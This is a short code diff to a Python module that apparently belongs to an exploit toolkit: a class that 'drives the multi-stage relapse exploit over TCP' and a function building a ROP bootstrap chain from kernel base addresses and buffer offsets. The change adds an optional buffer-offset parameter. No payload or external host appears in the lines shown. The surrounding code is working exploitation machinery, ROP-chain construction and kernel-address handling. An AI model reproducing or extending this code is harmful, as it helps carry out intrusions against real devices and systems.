@@ -101,7 +101,8 @@ def _patch_post_esc(bin_data):
 class RelapseOrchestrator(RelapseStageMixin):
     """Drives the multi-stage relapse exploit over TCP."""
 
-    def __init__(self, conn, N, LC, LK_base, kernel_base, fw, ko):
+    def __init__(self, conn, N, LC, LK_base, kernel_base, fw, ko,
+                 buf_data_off=None):
         self.conn = conn
         self.N = N
         self.LC = LC
@@ -116,7 +117,7 @@ class RelapseOrchestrator(RelapseStageMixin):
         self.ro = ro
         self.tune = RELAPSE_TUNE
 
-        buf_off = rop.N_BUF_RECV
+        buf_off = buf_data_off if buf_data_off is not None else rop.N_BUF_RECV
         self.BUF = N + buf_off
         self.CONN_FD_LOC = self.N + rop.N_OFF_CONN_FD
         self.SCRATCH = self.BUF + 0x2000
@@ -929,9 +930,10 @@ class RelapseOrchestrator(RelapseStageMixin):
         return False
 
 
-def build_chain_relapse(N, LC, LK_base, base, kernel_base, ko):
+def build_chain_relapse(N, LC, LK_base, base, kernel_base, ko,
+                        buf_data_off=None):
     """Bootstrap chain: echo test + reload_loop into CHAIN_B."""
-    buf_off = rop.N_BUF_RECV
+    buf_off = buf_data_off if buf_data_off is not None else rop.N_BUF_RECV
     BUF = N + buf_off
     CHAIN_B = N + buf_off + 0x41E90
     RELOAD_SIZE = _RELOAD_SIZE
